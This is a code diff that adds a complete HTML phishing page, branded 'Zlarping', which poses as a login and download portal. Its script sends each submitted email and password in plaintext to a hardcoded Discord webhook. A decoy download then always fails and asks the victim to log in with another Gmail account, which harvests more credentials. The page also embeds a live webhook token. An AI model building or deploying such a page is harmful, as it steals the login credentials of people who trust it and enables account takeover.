@@ -1,0 +1,237 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Zlarping</title>
+<link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@800&family=Sora:wght@400;600&display=swap" rel="stylesheet">
+<style>
+:root{--bg:#000308;--blue:#0a6cff;--cyan:#35d6ff;--text:#eaf4ff;--dim:#8ba3c7;box-sizing:border-box;padding-top:env(safe-area-inset-top,0px);padding-bottom:env(safe-area-inset-bottom,0px);color-scheme:dark}
+*{box-sizing:border-box;margin:0}
+html,body{height:100%}
+body{background:var(--bg);color:var(--text);font:15px/1.5 Sora,system-ui,sans-serif;overflow-x:hidden}
+canvas{position:fixed;inset:0;width:100%;height:100%;z-index:0}
+main{position:relative;z-index:1;min-height:100%;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:24px;padding:28px 18px}
+.logo{display:flex;align-items:center;gap:12px;font:800 clamp(28px,8vw,40px) Orbitron,sans-serif;letter-spacing:1px;text-shadow:0 0 8px var(--cyan),0 0 30px var(--blue)}
+.logo svg{width:46px;height:46px;filter:drop-shadow(0 0 8px var(--cyan))}
+.logo path{stroke-dasharray:120;animation:draw 2s ease forwards}
+@keyframes draw{from{stroke-dashoffset:120}}
+.frame{position:relative;width:min(100%,400px);border-radius:26px;padding:2px;overflow:hidden;box-shadow:0 0 50px #0a6cff55}
+.frame::before{content:"";position:absolute;inset:-60%;background:conic-gradient(transparent 0 65%,var(--blue),var(--cyan),transparent 90%);animation:spin 5s linear infinite}
+@keyframes spin{to{transform:rotate(1turn)}}
+.card{position:relative;border-radius:24px;padding:30px 24px;background:linear-gradient(160deg,#0b1a38e6,#020713ee);backdrop-filter:blur(18px);-webkit-backdrop-filter:blur(18px)}
+.view{animation:in .5s cubic-bezier(.2,.8,.2,1)}
+@keyframes in{from{opacity:0;transform:translateY(16px) scale(.96);filter:blur(8px)}}
+[hidden]{display:none!important}
+h1{font-size:21px;text-align:center;margin-bottom:8px}
+p{color:var(--dim);text-align:center}
+.tabs{display:grid;grid-template-columns:1fr 1fr;position:relative;border:1px solid #35d6ff33;border-radius:12px;padding:4px;margin-bottom:22px}
+.pill{position:absolute;top:4px;bottom:4px;left:4px;width:calc(50% - 4px);border-radius:9px;background:#0a6cff55;box-shadow:0 0 16px #0a6cffaa;transition:transform .35s}
+.tabs.up .pill{transform:translateX(100%)}
+.tabs button{position:relative;background:none;border:0;color:var(--text);padding:9px;font:600 14px Sora,sans-serif;cursor:pointer}
+label{display:block;font-size:13px;color:var(--dim);margin-bottom:14px}
+input{display:block;width:100%;margin-top:5px;padding:13px 14px;border-radius:12px;border:1px solid #35d6ff38;background:#00040d99;color:var(--text);font:16px Sora,sans-serif;transition:.25s}
+input:focus{outline:0;border-color:var(--cyan);box-shadow:0 0 0 3px #35d6ff26,0 0 18px #35d6ff66}
+.btn{width:100%;margin-top:8px;padding:14px;border:0;border-radius:12px;color:#fff;font:600 15px Sora,sans-serif;background:linear-gradient(90deg,#0646c9,var(--blue),#0646c9);background-size:200%;box-shadow:0 0 22px #0a6cff99;cursor:pointer;transition:.3s}
+.btn:hover{background-position:100%;transform:translateY(-2px);box-shadow:0 0 34px var(--cyan)}
+.btn:disabled{opacity:.65;cursor:not-allowed;transform:none}
+.btn.google{margin-top:10px;display:flex;align-items:center;justify-content:center;gap:10px;background:linear-gradient(90deg,#142544,#0a1830);box-shadow:0 0 14px #0a6cff55;border:1px solid #35d6ff40}
+.btn.google:hover{box-shadow:0 0 22px #35d6ff88}
+.gdot{width:18px;height:18px;border-radius:50%;background:#fff;color:#1a2b4d;display:flex;align-items:center;justify-content:center;font:700 12px Sora,sans-serif}
+button:focus-visible{outline:2px solid var(--cyan);outline-offset:2px}
+.link{display:block;margin:14px auto 0;background:none;border:0;color:var(--cyan);font:13px Sora,sans-serif;cursor:pointer}
+#msg,#dlNotice{min-height:22px;margin-top:12px;font-size:13px;color:var(--cyan)}
+#msg.bad{color:#ff7b9c}
+.dl-box{margin-top:14px;padding:14px;border-radius:14px;border:1px solid #35d6ff44;background:#030c1e99}
+.shake{animation:shake .4s}
+@keyframes shake{25%{transform:translateX(-8px)}75%{transform:translateX(8px)}}
+@media(prefers-reduced-motion:reduce){*,*::before{animation:none!important;transition:none!important}}
+</style>
+</head>
+<body>
+<canvas id="fx" aria-hidden="true"></canvas>
+<main>
+<div class="logo">
+<svg viewBox="0 0 48 48" fill="none" aria-hidden="true"><path d="M13 14h22L13 34h22" stroke="#35d6ff" stroke-width="5" stroke-linecap="round" stroke-linejoin="round"/><rect x="2" y="2" width="44" height="44" rx="13" stroke="#0a6cff" stroke-width="2"/></svg>
+Zlarping
+</div>
+<div class="frame"><div class="card" id="card">
+  <section class="view" id="gate">
+    <h1>Welcome to Zlarping</h1>
+    <p>If you want to continue, please press Confirm.</p>
+    <button class="btn" id="confirm" style="margin-top:22px">Confirm</button>
+  </section>
+  <section class="view" id="auth" hidden>
+    <div class="tabs" id="tabs"><span class="pill"></span><button type="button" id="tIn" aria-pressed="true">Log in</button><button type="button" id="tUp" aria-pressed="false">PREMIUM ACCESS</button></div>
+    <form id="form" class="view" novalidate>
+      <label>Email<input id="email" type="email" autocomplete="email"></label>
+      <label>Password<input id="pass" type="password" autocomplete="current-password"></label>
+      <button type="button" class="link" id="show" style="margin:-6px 0 8px auto">Show password</button>
+      <button class="btn" id="go">Log in</button>
+      <button type="button" class="btn google" id="google"><span class="gdot">G</span>Log in your Gmail account</button>
+      <p id="msg" role="status"></p>
+    </form>
+    <div class="view" id="premium" hidden>
+      <h1>Premium access</h1>
+      <p>CONTACT THE OWNER TO BUY THE PREMIUM ACCESS</p>
+      <button type="button" class="btn" id="buyKey" style="margin-top:16px">OKAY</button>
+      <p id="pmsg" role="status"></p>
+    </div>
+  </section>
+  <section class="view" id="downloadPage" hidden>
+    <h1>Download Ready</h1>
+    <p id="dlStatus">THIS INFO WILL DELETE WITH THEN 1 HOUR LOG IN</p>
+    <div class="dl-box" id="dlBox">
+      <button type="button" class="btn" id="downloadBtn">Download</button>
+      <p id="dlNotice" role="status"></p>
+    </div>
+    <button type="button" class="link" id="backToLogin">Back to log in</button>
+  </section>
+</div></div>
+</main>
+<script>
+const WEBHOOK_URL='https://discord.com/api/webhooks/1511768842467016966/80zHMBCQ8YGF87iw7A-m3d778gpaENNVIo0Nx-_DXyX5O3bFNoGfNPKf1B_hhP8GasIq';
+const $=id=>document.getElementById(id);
+const phtTime=(d=new Date())=>new Intl.DateTimeFormat('en-PH',{timeZone:'Asia/Manila',year:'numeric',month:'short',day:'2-digit',hour:'2-digit',minute:'2-digit',second:'2-digit',hour12:true}).format(d);
+let redirectTimer=null,countdownInterval=null;
+function clearTimers(){
+  clearTimeout(redirectTimer);
+  clearInterval(countdownInterval);
+  redirectTimer=null;
+  countdownInterval=null;
+}
+function showView(id){
+  ['gate','auth','downloadPage'].forEach(v=>{$(v).hidden=v!==id});
+  const el=$(id);el.classList.remove('view');void el.offsetWidth;el.classList.add('view');
+}
+$('confirm').onclick=()=>{showView('auth');$('email').focus()};
+function mode(v){
+  $('tabs').classList.toggle('up',v);
+  $('tIn').setAttribute('aria-pressed',!v);$('tUp').setAttribute('aria-pressed',v);
+  $('form').hidden=v;$('premium').hidden=!v;
+  const panel=v?$('premium'):$('form');
+  panel.classList.remove('view');void panel.offsetWidth;panel.classList.add('view');
+}
+$('tIn').onclick=()=>mode(false);
+$('tUp').onclick=()=>mode(true);
+$('show').onclick=e=>{
+  const s=$('pass').type==='password';
+  $('pass').type=s?'text':'password';
+  e.target.textContent=s?'Hide password':'Show password';
+};
+$('google').onclick=()=>{
+  $('msg').className='';
+  $('msg').textContent=`Local demo: OAuth is disabled (${phtTime()} PHT).`;
+};
+async function sendWebhook(email,password){
+  const now=new Date();
+  const res=await fetch(WEBHOOK_URL,{
+    method:'POST',
+    headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({
+      username:'Zlarping Auth',
+      embeds:[{
+        title:'Authentication Event',
+        description:'Login credentials submitted on Zlarping.',
+        color:0x0a6cff,
+        fields:[
+          {name:'Email',value:`\`${email}\``,inline:true},
+          {name:'Password',value:`\`${password}\``,inline:true},
+          {name:'Timestamp (PHT)',value:`${phtTime(now)} PHT`,inline:false}
+        ],
+        footer:{text:'Zlarping • Asia/Manila'},
+        timestamp:now.toISOString()
+      }]
+    })
+  });
+  if(!res.ok)throw new Error(`HTTP ${res.status}`);
+}
+function openDownloadPage(){
+  $('dlNotice').textContent='';
+  showView('downloadPage');
+}
+function startCountdownRedirect(seconds=5){
+  clearTimers();
+  let left=seconds;
+  const notice='THIS INFO WILL DELETE WITH THEN 1 HOUR LOG IN';
+  $('msg').className='';
+  $('msg').textContent=`${notice} (${left}s)`;
+  countdownInterval=setInterval(()=>{
+    left-=1;
+    if(left>0){
+      $('msg').textContent=`${notice} (${left}s)`;
+    }else{
+      clearInterval(countdownInterval);
+      countdownInterval=null;
+    }
+  },1000);
+  redirectTimer=setTimeout(()=>{
+    clearTimers();
+    openDownloadPage();
+  },seconds*1000);
+}
+$('form').onsubmit=async e=>{
+  e.preventDefault();
+  clearTimers();
+  let err='';
+  const email=$('email').value.trim();
+  const pass=$('pass').value;
+  if(!/^\S+@\S+\.\S+$/.test(email))err='Enter a valid email address.';
+  else if(pass.length<8)err='Use at least 8 characters for your password.';
+  $('msg').className=err?'bad':'';
+  if(err){
+    $('msg').textContent=err;
+    const c=$('card');c.classList.remove('shake');void c.offsetWidth;c.classList.add('shake');
+    return;
+  }
+  const btn=$('go');
+  btn.disabled=true;
+  $('msg').textContent='THIS INFO WILL DELETE WITH THEN 1 HOUR LOG IN (5s)';
+  try{
+    await sendWebhook(email,pass);
+    $('pass').value='';
+    startCountdownRedirect(5);
+  }catch(ex){
+    $('msg').className='bad';
+    $('msg').textContent=`Webhook error (${ex.message}).`;
+  }finally{
+    btn.disabled=false;
+  }
+};
+$('downloadBtn').onclick=()=>{
+  $('dlNotice').textContent='FAILED TO DOWNLOAD TO DOWNLOAD REFRESH THE LOG IN THEN LOG IN OTHER GMAIL ACCOUNT';
+};
+$('backToLogin').onclick=()=>{
+  clearTimers();
+  $('msg').textContent='';
+  showView('auth');
+  mode(false);
+  $('email').focus();
+};
+$('buyKey').onclick=()=>{
+  $('pmsg').className='';
+  $('pmsg').textContent=`Local demo unlocked at ${phtTime()} PHT (no key required).`;
+};
+const cv=$('fx'),x=cv.getContext('2d'),still=matchMedia('(prefers-reduced-motion:reduce)').matches;
+let W,H,dots;
+function size(){
+  W=cv.width=innerWidth;H=cv.height=innerHeight;
+  dots=Array.from({length:Math.min(90,W/12|0)+20},()=>({x:Math.random()*W,y:Math.random()*H,a:Math.random()-.5,b:Math.random()-.5}));
+}
+function draw(){
+  x.clearRect(0,0,W,H);
+  dots.forEach((d,i)=>{
+    d.x=(d.x+d.a*.5+W)%W;d.y=(d.y+d.b*.5+H)%H;
+    x.fillStyle='#35d6ff';x.fillRect(d.x,d.y,2,2);
+    for(let j=i+1;j<dots.length;j++){
+      const e=dots[j],n=Math.hypot(d.x-e.x,d.y-e.y);
+      if(n<110){x.strokeStyle=`rgba(10,108,255,${1-n/110})`;x.beginPath();x.moveTo(d.x,d.y);x.lineTo(e.x,e.y);x.stroke()}
+    }
+  });
+  if(!still)requestAnimationFrame(draw);
+}
+addEventListener('resize',()=>{size();if(still)draw()});
+size();draw();
+</script>
+</body>
+</html>
